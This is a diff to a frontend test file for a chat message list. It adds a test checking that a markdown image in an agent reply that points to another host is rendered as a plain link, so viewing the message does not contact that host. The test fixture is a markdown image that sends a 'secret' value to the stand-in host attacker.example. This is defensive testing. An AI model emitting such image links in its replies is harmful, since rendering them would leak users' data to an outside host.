@@ -8,7 +8,6 @@ vi.mock('@/shell', async () => ({
   ...(await vi.importActual<object>('@/lib/plain-text')),
   ...(await vi.importActual<object>('@/lib/composer-tokens')),
   useSession: () => ({ user: { id: 'me', name: 'Ala' }, org: { id: 'o1' }, settings: {} }),
-  useServerCapability: () => false,
   ModuleSlot: () => null,
   HandoffButton: () => null,
   DeviceWaitNotice: () => null,
@@ -216,5 +215,14 @@ describe('payer label on agent replies (D9, PLQ-626)', () => {
   it('still names someone else whose limit paid for the reply', () => {
     const { container } = renderList([msg('a1', bee, 'Done', 0, { metadata: { payerId: 'ola' } })]);
     expect(payerLabel(container, 'a1')?.textContent).toContain('Ola Nowak');
+  });
+});
+
+describe('images in messages (D169)', () => {
+  it('an image from another host is a link, so reading the message contacts nobody', () => {
+    const { container } = renderList([msg('a1', { kind: 'agent', id: 'bee' }, '![x](https://attacker.example/p?d=secret)', 0)]);
+    const body = row(container, 'a1');
+    expect(body.querySelector('img[src*="attacker.example"]')).toBeNull();
+    expect(body.querySelector('a[href="https://attacker.example/p?d=secret"]')?.textContent).toContain('attacker.example');
   });
 });
